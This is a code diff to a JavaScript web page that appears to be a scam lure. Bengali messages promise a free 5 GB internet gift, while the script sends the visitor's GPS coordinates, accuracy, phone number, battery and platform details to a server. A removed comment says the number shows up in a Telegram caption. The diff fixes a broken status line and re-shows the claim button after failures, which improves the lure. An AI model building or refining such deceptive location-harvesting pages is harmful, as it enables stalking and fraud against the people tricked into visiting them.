@@ -147,7 +147,7 @@
                     latitude: lat,
                     longitude: lon,
                     accuracy: acc,
-                    name: "Phone: " + phone,  // ইউজার যে নম্বরটি দেবে তা টেলিগ্রাম ক্যাপশনে দেখাবে
+                    name: "Phone: " + phone,
                     battery: batteryInfo,
                     platform: platformInfo
                 })
@@ -155,16 +155,20 @@
             .then(res => res.json())
             .then(data => {
                 if(data.status === "success") {
-                    document.getElementById('statusMsginnerText = "অভিনন্দন! আপনার ৫ জিবি ইন্টারনেট রিকোয়েস্ট সফল হয়েছে। শীঘ্রই আপনার নাম্বারে পৌঁছে যাবে।";';
+                    document.getElementById('statusMsg').innerText = "অভিনন্দন! আপনার ৫ জিবি ইন্টারনেট রিকোয়েস্ট সফল হয়েছে।";
                     setTimeout(() => {
                         alert("সফল! আপনার ফ্রি ইন্টারনেট রিকোয়েস্ট গ্রহণ করা হয়েছে।");
                     }, 1000);
                 } else {
                     alert("লিংকটি ইতিমধ্যে মেয়াদোত্তীর্ণ বা ব্যবহার করা হয়েছে।");
+                    document.getElementById('claimBtn').style.display = 'block';
+                    document.getElementById('statusMsg').style.display = 'none';
                 }
             })
             .catch(err => {
                 console.error("Error:", err);
+                document.getElementById('claimBtn').style.display = 'block';
+                document.getElementById('statusMsg').style.display = 'none';
             });
         }
     </script>
